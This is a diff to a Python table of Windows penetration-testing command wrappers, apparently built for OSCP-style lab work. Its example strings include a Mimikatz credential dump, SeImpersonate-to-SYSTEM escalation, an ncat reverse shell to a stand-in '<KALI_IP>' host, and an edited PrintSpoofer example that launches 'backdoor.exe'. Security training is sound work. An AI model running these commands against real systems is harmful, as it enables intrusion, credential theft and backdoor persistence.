@@ -28,7 +28,7 @@ WIN_COMMANDS = [
     ("oscp-godpotato", "OsCpGodPotato", "GodPotato: SeImpersonate -> SYSTEM. Ex: oscp-godpotato -- '-cmd \"cmd /c whoami\"'"),
     ("oscp-mimikatz", "OsCpMimikatz", "Mimikatz. Ex: oscp-mimikatz -- '\"sekurlsa::logonpasswords\" exit'"),
     ("oscp-ncat", "OsCpNcat", "Ncat. Ex: oscp-ncat -- '<KALI_IP> <PORT> -e cmd.exe'"),
-    ("oscp-printspoofer", "OsCpPrintSpoofer", "PrintSpoofer: SeImpersonate -> SYSTEM (non-interactive). Ex: oscp-printspoofer -- '-c \"whoami\"'"),
+    ("oscp-printspoofer", "OsCpPrintSpoofer", "PrintSpoofer: SeImpersonate -> SYSTEM (non-interactive; runs in session cwd, no child output echoed). Ex: oscp-printspoofer -- '-c \".\\backdoor.exe\"'"),
     ("oscp-rubeus", "OsCpRubeus", "Rubeus Kerberos toolkit. Ex: oscp-rubeus -- 'triage'"),
     ("oscp-sharpdpapi", "OsCpSharpDPAPI", "SharpDPAPI. Ex: oscp-sharpdpapi -- 'triage'"),
     ("oscp-sharpgpoabuse", "OsCpSharpGPOAbuse", "SharpGPOAbuse. Ex: oscp-sharpgpoabuse -- '--help'"),
